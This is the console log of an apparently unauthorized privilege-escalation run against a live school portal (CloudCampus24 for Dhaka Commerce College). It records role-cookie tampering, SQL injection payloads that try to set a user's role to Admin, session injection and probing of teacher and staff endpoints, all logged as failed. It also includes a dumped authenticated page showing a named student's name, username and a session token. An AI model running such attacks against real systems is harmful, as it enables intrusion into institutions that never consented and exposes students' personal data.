@@ -1,0 +1,768 @@
+================================================================================
+[0;36mPrivilege Escalation - Role Manipulation Attack[0m
+================================================================================
+
+[1;33m[STEP 1] Establishing Session & Analyzing Cookies[0m
+================================================================================
+
+[0;32m[+] CSRF Token: kOiv-TSmOhp4dBUEeMncFHeZaKyhRJ...[0m
+[0;32m[+] Login successful[0m
+
+[1;33m[*] Analyzing session cookies:[0m
+
+
+[1;33m[STEP 2] Attempting Cookie Manipulation[0m
+================================================================================
+
+[1;33m[*] Test 1: Adding 'Role=Admin' cookie[0m
+[0;31m[-] Failed[0m
+
+[1;33m[*] Test 2: Testing with modified session parameters[0m
+
+[1;33m[STEP 3] Parameter-Based Privilege Escalation[0m
+================================================================================
+
+[1;33m[*] Testing parameter-based escalation[0m
+
+[1;33m[STEP 4] Testing Account/Role Switching Features[0m
+================================================================================
+
+[1;33m[*] Searching for role switch endpoints[0m
+[0;32m[+] Potential role switch at: /Home/SetClient?ClientId=24&StudentId=1[0m
+
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="keywords" content="School Management Software, Result Management Software, Desh Universal Pvt. Limited, DUPL, Cloud Campus 24">
+    <meta name="author" content="Desh Universal Pvt. Limited DUPL">
+    <meta name="description" content="Cloud Campus 24" />
+        <title>CloudCampus24</title>
+    <!-- Google tag (gtag.js) -->
+<script async src="https://www.googletagmanager.com/gtag/js?id=G-LGBTLXW63H"></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag(){dataLayer.push(arguments);}
+  gtag('js', new Date());
+
+  gtag('config', 'G-LGBTLXW63H');
+</script>
+
+    <link href="/Content/admin-css?v=TB45Ue8lCH4132foaB2q2bfakgNT6wg0FZZ0iFT_-hg1" rel="stylesheet"/>
+
+    <script src="/bundles/modernizr?v=inCVuEFe6J4Q07A0AcRsbJic_UE5MwpRMNGcOtk94TE1"></script>
+
+    <script src="/bundles/jquery?v=2u0aRenDpYxArEyILB59ETSCA2cfQkSMlxb6jbMBqf81"></script>
+
+    <script src="/bundles/common-js?v=QoBM4PK6enaQvB47n07kBYT54s1-4BsNhKbcYtgYptE1"></script>
+
+    <script src="/bundles/singalr?v=X1D8QVorupVtydBiuHh8eemyr9VWjTnvzdmEss6Znz01"></script>
+
+    <script src="/bundles/sweet-alert?v=BtTlNjIfitcvLML9kAO7hdC5dsix2C1LKEhJnKMBw6g1"></script>
+
+    <script src="/signalr/hubs"></script>
+    <script src="/bundles/admin-js?v=dtT8lLcoRAAh1Qbs_qq2GeQnxM_47xrVges8RAi8vSg1"></script>
+
+<script type="text/javascript">
+        $(function() {
+            var notification = $.connection.notification;
+            notification.client.notify = function() {
+                getNotification();
+            };
+
+            notification.client.logOutNotifier = function (userName) {            
+                console.log(userName);  
+                document.getElementById('logoutForm').submit();
+            };
+            $.connection.hub.start().done(function() {
+                    getNotification();
+                });
+        });
+        function getNotification() {
+            $.getJSON("/api/v1/notification/notify/635315",
+            function (notification) {
+            $(".js-notifications-count")
+                .text(notification.TotalAlerts)
+                .removeClass("hide")
+                .addClass("animated bounceInDown");
+            var compiled = renderTemplate('Notification', { notification: notification }, '/Templates/Shared');
+            $('#all-notifications').html(compiled);
+                });
+
+    };
+
+    function makeRead(arg) {
+        var $this = $(arg);
+        $this.closest(".notification-item").remove();
+    var notifyId = $this.attr("data-alert-id");
+        var isTspDb = $this.attr("data-is-tspdb");
+    if ($this.hasClass("readable") && notifyId) {
+        $.post("/api/v1/notification/makeasread/",
+            {
+                "NotifyId": notifyId,
+                "IsRead": true,
+                "IsTspDb": isTspDb
+            }, function (result) {
+
+            });
+    }
+    if (notifyId) {
+        $.getJSON(`/api/v1/notification/message/${notifyId}`,
+            function (message) {
+                var compiled = renderTemplate('NotificationMessage', { message: message.MessageText }, '/Templates/Shared');
+                $('#modelContent').html(compiled);
+                $('#myModal').modal('show');
+            });
+    }
+}
+
+    function hideNotification(arg) {
+        var $this = $(arg);
+        var notifyId = $this.attr("data-alert-id");
+        var isTspDb = $this.attr("data-is-tspdb");
+        //alert(notifyId)
+        //if ($this.hasClass("readable") && notifyId) {
+        //    $.post("/api/v1/notification/makeasread/",
+        //        {
+        //            "NotifyId": notifyId,
+        //            "IsRead": true,
+        //            "IsTspDb": isTspDb
+        //        }, function (result) {
+
+        //        });
+        //}
+        //if (notifyId) {
+        //    $.getJSON(`/api/v1/notification/message/${notifyId}`,
+        //        function (message) {
+        //            var compiled = renderTemplate('NotificationMessage', { message: message.MessageText }, '/Templates/Shared');
+        //            $('#modelContent').html(compiled);
+        //            $('#myModal').modal('show');
+        //        });
+        //}
+
+        $.post("/api/v1/notification/hide-notification/",
+                {
+                    "NotifyId": notifyId,
+                    "IsTspDb": isTspDb
+                }, function (result) {
+
+            });
+        $this.closest(".notification-item").remove();
+        //$(this).parent().parent().parent().remove();
+    }
+
+
+</script>
+
+    
+    <style>
+        .user-panel-hader {
+            position: relative;
+            width: 100%;
+            overflow: hidden;
+        }
+
+            .user-panel-hader > .info {
+                padding: 10px 0px 5px 0px;
+                line-height: 1;
+                position: absolute;
+                left: 50px;
+            }
+
+            .user-panel-hader > .image > img {
+                width: 100%;
+                max-width: 45px;
+                height: auto;
+            }
+
+        .img-header-sml {
+            width: 100%;
+            max-width: 45px;
+            height: auto;
+        }
+
+        .user-panel-hader > .info > p {
+            font-weight: 600;
+            margin-bottom: 9px;
+            font-size: 12px;
+            text-align: left;
+            white-space: normal;
+        }
+
+        .user-panel {
+            background: url(/Images/cloud-campus.png) no-repeat !important;
+            background-position: center !important;
+            background-size: contain !important;
+            position: relative;
+            width: 100%; /*padding: 10px 10px 20px 10px;*/
+            padding: 26px 20px;
+            overflow: hidden;
+            background-color: white !important;
+        }
+
+        .footer-helpline {
+            max-width: 230px;
+            background: #fff;
+            padding: 10px 10px 0 10px;
+            color: #444;
+            border-top: 1px solid #d2d6de;
+        }
+
+        #talkbubble {
+            width: 190px;
+            height: 100px;
+            background: white;
+            position: absolute;
+            /*bottom: 10px;*/
+            right: 10px;
+            -moz-border-radius: 10px;
+            -webkit-border-radius: 10px;
+            border-radius: 10px;
+            padding: 10px;
+        }
+
+            #talkbubble:before {
+                content: "";
+                position: absolute;
+                right: 100%;
+                top: 26px;
+                width: 0;
+                height: 0;
+                border-top: 13px solid transparent;
+                border-right: 26px solid white;
+                border-bottom: 13px solid transparent;
+            }
+    </style>
+</head>
+<body class="skin-blue sidebar-mini">
+    <div class="wrapper">
+        <header class="main-header">
+
+            <a href="/" class="logo">
+                <span class="logo-mini">
+                    <img src="/Uploads/Institutes/Logo/dcc-logo.jpg" class="img-header-sml" alt="Cloud Campus24 Portal" />
+                </span>
+                <div class="logo-lg">
+                    <div class="user-panel-hader">
+                        <div class="pull-left image">
+                            <img src="/Uploads/Institutes/Logo/dcc-logo.jpg" class="img-circle" alt="Dhaka Commerce College" />
+                        </div>
+                        <div class="pull-left info">
+                            <p>Dhaka Commerce College</p>
+                        </div>
+                    </div>
+                </div>
+            </a>
+
+            <nav class="navbar navbar-static-top" role="navigation">
+                <a href="#" class="sidebar-toggle" data-toggle="offcanvas" role="button">
+                    <span class="sr-only">Toggle navigation</span>
+                </a>
+                <div class="navbar-custom-menu">
+                    <ul class="nav navbar-nav">
+
+                        <li class="dropdown notifications-menu" id="all-notifications">
+                        </li>
+                        
+
+<style>
+    a.btn-info.black-text {
+        background-color: #337ab7 !important;
+        color: white !important;
+    }
+
+    a.btn-info.black-text:hover {
+        background-color: #2e6da4 !important;
+        color: white !important;
+    }
+
+    a.btn-warning.black-text {
+        background-color: #c44f42 !important;
+        color: white !important;
+    }
+
+    a.btn-warning.black-text:hover {
+        background-color: #E16353 !important;
+        color: white !important;
+    }
+
+    a.btn.btn-primary.black-text,
+    a.btn.btn-primary.btn-block.btn-flat.black-text {
+        background-color: #F5B349 !important;
+        color: white !important;
+        border-color: #F5B349 !important;
+    }
+
+    a.btn.btn-primary.black-text:hover,
+    a.btn.btn-primary.btn-block.btn-flat.black-text:hover {
+        background-color: #d89d38 !important;
+        color: white !important;
+        border-color: #d89d38 !important;
+    }
+</style>
+
+<li class="dropdown user user-menu">
+    <a href="#" class="dropdown-toggle" data-toggle="dropdown">
+        <img src="/Images/user.png" class="user-image" alt="DHA570292@dcc" />
+        <span>BYAZID NOOR AZAD</span>
+    </a>
+    <ul class="dropdown-menu">
+        <li class="user-header">
+            <img src="/Images/user.png" class="img-circle" alt="DHA570292@dcc" />
+            <p>
+                BYAZID NOOR AZAD
+                <small><strong>User Name: </strong>DHA570292@dcc</small>
+                <small><strong>Institute: </strong>Dhaka Commerce College</small>
+            </p>
+        </li>
+        <!-- Menu Body -->
+        <li class="user-body">
+            <div class="col-xs-12 text-center">
+                <a href="/UserProfile/ChangePassword" class="btn btn-primary btn-block btn-flat black-text">Change Password</a>
+            </div>
+
+        </li>
+        <li class="user-footer">
+            <div class="pull-left">
+                <a href="/UserProfile/ProfileFull" class="btn btn-info btn-flat black-text">
+                    Profile
+                </a>
+            </div>
+            <div class="pull-right">
+<form action="/UserAuth/LogOff" id="logoutForm" method="post"><input name="__RequestVerificationToken" type="hidden" value="evPfZLLj05z8lTmqA3hZc4-Pf03trJdDojRKCIkR_UNQfkpJL6t6oBop0i16PGS0mOIcTRUe926di7m7kHCdiSx-jvZqWsSbqescYlw9bzFLWtAgpzO1Gq4GVzCo9o7L2RA44R0nSYRxNISw_hjfLQ2" /></form>                <a href="javascript:document.getElementById('logoutForm').submit()" class="btn btn-warning btn-flat black-text">Sign out</a>
+            </div>
+        </li>
+    </ul>
+</li>
+
+                        <li>
+                            <a href="#" data-toggle="control-sidebar">
+                                <i class="fa fa-question-circle-o"></i>
+                            </a>
+                        </li>
+                    </ul>
+                </div>
+            </nav>
+        </header>
+        <aside class="main-sidebar">
+            <section class="sidebar">
+                
+
+                
+
+                    <header class="main-header">
+                        <div class="logo" style="background-color:white!important;">
+                            <span class="logo-mini">
+                                <img src="/Images/cloud-campus-brand-sm.png" class="img" alt="Cloud Campus24 Portal" />
+                            </span>
+                            <span class="logo-lg user-panel-hader">
+                                <img src="/Images/cloud-campus.png" class="img" alt="Cloud Campus24 Portal" />
+                            </span>
+                        </div>
+                    </header>
+
+
+                
+
+                <ul class="sidebar-menu azr-nav" id="main-menu">
+
+
+    <li class="active">
+        <a href="/">
+            <span class="icon fa fa-tachometer"></span><span class="title">Dashboard</span>
+        </a>
+    </li>
+
+
+
+
+
+
+            <li class="treeview">
+                <a href="#" class="" data-menu-id="45">
+                    <i class="icon fa fa-list"></i> <span>Student Account</span>
+                    <i class="fa fa-angle-left pull-right"></i>
+                </a>
+                <ul class="treeview-menu">
+                                <li class="active">
+                <a href="/Student/StudentProfile">
+                    <span class="icon fa fa-tags"></span><span class="title">Profile</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Report/AccademicTranscript/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Transcript</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Student/Attendance/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Attendance</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Student/CaseHistory">
+                    <span class="icon fa fa-tags"></span><span class="title">Case History</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/SICS/AdmitCard">
+                    <span class="icon fa fa-tags"></span><span class="title">Admit Card</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Student/Evaluation/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Evaluation Transcript</span>
+                </a>
+            </li>
+
+                </ul>
+            </li>
+            <li class="treeview">
+                <a href="#" class="" data-menu-id="50">
+                    <i class="icon fa fa-list"></i> <span>Fees</span>
+                    <i class="fa fa-angle-left pull-right"></i>
+                </a>
+                <ul class="treeview-menu">
+                                <li class="">
+                <a href="/Student/FinancialStatement/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Financial Statement</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/FeesPay/FeesPay">
+                    <span class="icon fa fa-tags"></span><span class="title">Fees Payment</span>
+                </a>
+            </li>
+
+                </ul>
+            </li>
+            <li class="treeview">
+                <a href="#" class="" data-menu-id="53">
+                    <i class="icon fa fa-list"></i> <span>Application</span>
+                    <i class="fa fa-angle-left pull-right"></i>
+                </a>
+                <ul class="treeview-menu">
+                                <li class="">
+                <a href="/Student/Feedback">
+                    <span class="icon fa fa-tags"></span><span class="title">Feedback</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Student/CovidVaccine/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Vaccine Update (COV19)</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Student/InsuranceInformation/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Insurance Enrollment</span>
+                </a>
+            </li>
+
+                </ul>
+            </li>
+            <li class="treeview">
+                <a href="#" class="" data-menu-id="285">
+                    <i class="icon fa fa-list"></i> <span>Diary &amp; Task</span>
+                    <i class="fa fa-angle-left pull-right"></i>
+                </a>
+                <ul class="treeview-menu">
+                                <li class="">
+                <a href="/Home/Calendar">
+                    <span class="icon fa fa-tags"></span><span class="title">Academic Calendar</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/DTM/MyDiaryNTask/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">My Diary &amp; Task</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/Crms/ClassRoutine/GetClassRoutine">
+                    <span class="icon fa fa-tags"></span><span class="title">Class Routine</span>
+                </a>
+            </li>
+            <li class="">
+                <a href="/DTM/ScheduledClass/CalendarStudent">
+                    <span class="icon fa fa-tags"></span><span class="title">Online Class Routine</span>
+                </a>
+            </li>
+
+                </ul>
+            </li>
+            <li class="treeview">
+                <a href="#" class="" data-menu-id="430">
+                    <i class="icon fa fa-list"></i> <span>Library</span>
+                    <i class="fa fa-angle-left pull-right"></i>
+                </a>
+                <ul class="treeview-menu">
+                                <li class="">
+                <a href="/Student/LibrarySearch/Index">
+                    <span class="icon fa fa-tags"></span><span class="title">Book Search &amp; Register</span>
+                </a>
+            </li>
+
+                </ul>
+            </li>
+
+
+
+                </ul>
+
+            </section>
+
+            
+
+        </aside>
+
+        <div class="content-wrapper">
+            <section class="content-header">
+                <div class="row">
+                    <div class="col-md-9" style="">
+                        <div class="page-titel">
+                            <div class="col-md-11" style="display:none">
+                                <marquee id="mrqTop" direction="left" scrollamount="5" onmouseover="this.stop()" onmouseout="this.start()" style="font-size: 1.10em;margin-top: 0.3em;margin-bottom: -0.6em;color:#2C5DC5;">
+
+                                </marquee>
+                            </div>
+                            <span id="PageHeader"> 500 - Internal Server Error</span>
+                            <small>
+                                <span id="PageDescription"> </span>
+                            </small>
+                        </div>
+                    </div>
+                    <div class="col-md-3" style="display:block">
+                        <div class="sidebar-form">
+                            <div class="input-group">
+                                <input type="text" class="form-control" placeholder="Search..." id="searchItem" onkeyup="searchTable($(this).val(), 'dataTable', 'dataItem')" />
+                                <span class="input-group-btn">
+                                    <button type="button" name="search" id="search-btn" class="btn btn-flat"><i class="fa fa-search"></i></button>
+                                </span>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </section>
+
+
+            <section class="content">
+                <span id="config-hidden">
+                    <input type="hidden" id="area-name" value="" />
+                    <input type="hidden" id="controller-name" value="" />
+                </span>
+                <div id="toast-alert" class="callout callout-info fade in" style="display: none;">
+                    <p></p>
+                </div>
+                <div id="mainContent" data-app-id="635315">
+                    
+
+
+
+
+<section class="content">
+
+    <div class="error-page">
+        
+        <h2 class="headline text-red"><span class="fa fa-bug"></span></h2>
+
+        <div class="error-content">
+            <h3><i class="fa fa-warning"></i> Oops! Something went wrong.</h3>
+
+            <p>
+                Details has been logged. We are sorry for this inconvenience. We will work on fixing that right away.
+                <br/>
+                <br/>
+                You may report to <a target="_blank" href="http://deshuniversal.com/contact-us"> Desh Universal Pvt. Limited</a>
+                about this error or simply navigate to <a class="btn btn-primary" href="/"> Home</a>
+            </p>
+
+
+        </div>
+    </div>
+    <!-- /.error-page -->
+
+   
+</section>
+
+                </div>
+<div id="splash-page" class="page-splash" style="display: none;">
+</div>
+<div id="side-alert" class="alert alert-success fade in" style="display: none;">
+    
+    <span></span>
+</div>
+<div class="modal fade" id="myModal" role="dialog" aria-labelledby="myModalLabel" aria-hidden="true" data-backdrop="static" data-keyboard="false">
+    <div class="modal-dialog">
+        <div class="modal-content" id="modelContent"></div>
+    </div>
+</div>
+            </section>
+        </div>
+
+        <footer class="main-footer">
+            <!-- Load Facebook SDK for JavaScript -->
+            <div id="fb-root"></div>
+            <script>
+                window.fbAsyncInit = function () {
+                    FB.init({
+                        xfbml: true,
+                        version: 'v9.0'
+                    });
+                };
+
+                (function (d, s, id) {
+                    var js, fjs = d.getElementsByTagName(s)[0];
+                    if (d.getElementById(id)) return;
+                    js = d.createElement(s); js.id = id;
+                    js.src = 'https://connect.facebook.net/en_US/sdk/xfbml.customerchat.js';
+                    fjs.parentNode.insertBefore(js, fjs);
+                }(document, 'script', 'facebook-jssdk'));
+            </script>
+
+            <!-- Your Chat Plugin code -->
+            <div class="fb-customerchat"
+                 attribution=setup_tool
+                 page_id="106347248066961">
+            </div>
+
+                <div class="text-center">
+                    Powered by <a href="http://cloudcampus24.com/" target="_blank">CloudCampus24</a> | Follow us on <a href="https://www.facebook.com/cloudcampus24" target="_blank">Facebook</a>
+                </div>
+        </footer>
+<aside class="control-sidebar control-sidebar-dark">
+    <!-- Create the tabs -->
+    <ul class="nav nav-tabs nav-justified control-sidebar-tabs">
+        <li class="active">
+            <a href="#control-sidebar-home-tab" data-toggle="tab" aria-expanded="true">
+                <i class="fa fa-home"></i>
+            </a>
+        </li>
+
+        <li class="">
+            <a href="#control-sidebar-settings-tab" data-toggle="tab" aria-expanded="false">
+                <i class="fa fa-gears"></i>
+            </a>
+        </li>
+    </ul>
+    <div class="tab-content">
+        <div class="tab-pane active" id="control-sidebar-home-tab">
+<section class="text-center logo-lg user-panel-hader">
+        <img src="/Images/cloud-campus.png" class="img" alt="Cloud Campus24 Portal" />
+    <p style="margin-top:10px">App <b>v1.15.0</b> | DB <b>v1.9.0</b></p>
+</section>
+<hr />
+
+    <section class="">
+        <h3 class="control-sidebar-heading" style="margin:0px">Helpline:</h3>
+        <h4>
+            <a href="tel:+8801791321068">+8801791321068</a>
+            <br /> <small>Sun to Thu 9.30 AM to 5.30 PM (Except Govt. Holiday)</small>
+        </h4>
+    </section>
+    <hr />
+
+<h3 class="control-sidebar-heading" style="margin:0px">Account(s)</h3>
+<ul class="control-sidebar-menu side-account">
+        <li class=''>
+            <a href="javascript:void(0);" onclick="switchClient(24,'37703')">
+                
+                <span class="">
+                    <img src="/Images/user.png" class="menu-icon bg-blue img-circle" />
+                </span>
+                <div class="menu-info">
+                    <h4 class="control-sidebar-subheading">
+                        <span style="display: block;">
+                            Dhaka Commerce College
+                        </span>
+                        <small class="">
+                            DCC
+                        </small>
+
+                    </h4>
+                </div>
+            </a>
+        </li>
+
+</ul>
+
+
+
+
+<script>
+
+    function switchClient(clientId, studentId) {
+        $.post(`/home/SetClient?ClientId=${clientId}&StudentId=${studentId}`, function (result) {
+            window.location.href = result.redirectTo;
+        });
+    }
+
+</script>
+
+        </div>
+        <!-- Settings tab content -->
+        <div class="tab-pane" id="control-sidebar-settings-tab">
+            <h3 class="control-sidebar-heading">No Setting Found</h3>
+            
+        </div><!-- /.tab-pane -->
+    </div>
+</aside>
+<div class='control-sidebar-bg'></div>
+
+
+    </div>
+
+    <a href="#" class="crunchify-top">
+        <i class="fa fa-angle-up active"></i>
+    </a>
+    
+    <script src="/bundles/jqueryval?v=x63JhYAtPoWfuvvzOG4ie0IbeC8KtI5Q_Ln6iJWChUE1"></script>
+
+    <script src="/bundles/jqueryunobtrusive?v=z-mw_iAgwXaI_lkqPwSokOi_XZZLuC-62QwghACK4eU1"></script>
+
+<script>
+    $(function() {
+    });
+
+    $(document).ajaxComplete(function () {
+        $.validator.unobtrusive.parse(document);
+    });
+</script>
+</body>
+</html>
+
+
+[1;33m[STEP 5] SQL Injection in Profile/Role Fields[0m
+================================================================================
+
+[1;33m[*] Testing SQL injection to modify role[0m
+[1;33m[*] Testing payload: '; UPDATE AspNetUsers SET Role='Admin' WHERE UserN...[0m
+[1;33m[*] Testing payload: '; UPDATE Users SET IsAdmin=1 WHERE UserName='DHA5...[0m
+[1;33m[*] Testing payload: ' OR 1=1; UPDATE AspNetUsers SET Role='Admin'--...[0m
+[1;33m[*] Checking if role was modified...[0m
+[0;31m[-] Role unchanged[0m
+
+[1;33m[STEP 6] Testing Direct Role Assignment Endpoints[0m
+================================================================================
+
+[1;33m[*] Attempting direct role assignment[0m
+
+[1;33m[STEP 7] Testing Session Manipulation[0m
+================================================================================
+
+[1;33m[*] Attempting to inject admin session data[0m
+[0;31m[-] Failed to gain admin access[0m
+
+[1;33m[STEP 8] Testing Teacher Role Escalation[0m
+================================================================================
+
+[1;33m[*] Attempting to access teacher endpoints[0m
+[0;31m[-] Blocked: /Teacher (404)[0m
+[0;31m[-] Blocked: /Teacher/Dashboard (404)[0m
+[0;31m[-] Blocked: /Teacher/Students (404)[0m
+[1;33m[~] Redirect: /Staff[0m
+[0;31m[-] Blocked: /Staff/Dashboard (404)[0m
+
+================================================================================
+[0;36mPrivilege Escalation Testing Complete[0m
+================================================================================
